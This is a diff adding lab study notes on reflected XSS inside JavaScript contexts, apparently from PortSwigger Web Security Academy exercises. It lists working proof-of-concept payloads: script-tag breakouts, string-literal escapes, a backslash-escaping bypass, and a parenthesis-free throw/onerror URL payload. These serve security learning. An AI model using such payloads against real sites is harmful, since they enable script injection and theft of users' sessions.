@@ -1,0 +1,63 @@
+<!-- XSS into javaScript -->
+
+<!-- 1. Reflected XSS into a JavaScript string with single quote and backslash escaped -->
+
+<!-- In the simplest case, it is possible to simply close the script tag that is enclosing
+  the existing JavaScript, and introduce some new HTML tags that will trigger execution of
+   JavaScript. For example, if the XSS context is as follows: 
+-->
+
+
+</script><img src=1 onerror=alert(document.domain)>
+
+
+
+<!-- 2. Reflected XSS into a JavaScript string with angle brackets HTML encoded -->
+
+<!-- In cases where the XSS context is inside a quoted string literal,
+  it is often possible to break out of the string and execute JavaScript directly. 
+  It is essential to repair the script following the XSS context, because any syntax errors
+   there will prevent the whole script from executing. 
+-->
+<!-- Some useful ways of breaking out of a string literal are: -->
+
+'-alert(document.domain)-'
+';alert(document.domain)//
+
+
+<!-- 3. Reflected XSS into a JavaScript string with angle brackets and double quotes HTML-encoded and single quotes escaped -->
+
+<!-- Some applications attempt to prevent input from breaking out of the JavaScript string by
+  escaping any single quote characters with a backslash. A backslash before a character tells
+   the JavaScript parser that the character should be interpreted literally, and not as a
+    special character such as a string terminator.
+ -->
+
+ For example, suppose that the input:
+';alert(document.domain)//
+
+gets converted to:
+\';alert(document.domain)//
+
+You can now use the alternative payload:
+\';alert(document.domain)//
+
+which gets converted to:
+\\';alert(document.domain)//
+
+
+
+<!-- 4. Reflected XSS in a JavaScript URL with some characters blocked -->
+<!-- Payload -->
+https://0a2300b803456dc480fa2b2b008f0026.web-security-academy.net/post?postId=5&%27},x=x=%3E{throw/**/onerror=alert,1337},toString=x,window%2b%27%27,{x:%27
+
+  <!-- Takeaways of the lab: 
+   1. We can pass more arguments than expected to a javascript function, and it will still work
+   without any error.
+   2. While the extra arguments won't affect the function behaviour, javascritp will execute it if 
+   it is a function or any code that changes the existing config.
+
+   3. We can use this behaviour to define an arrow function, and also execute it with subsequent
+   arguments without using '()' incase it is blocked by the server.
+  
+  -->
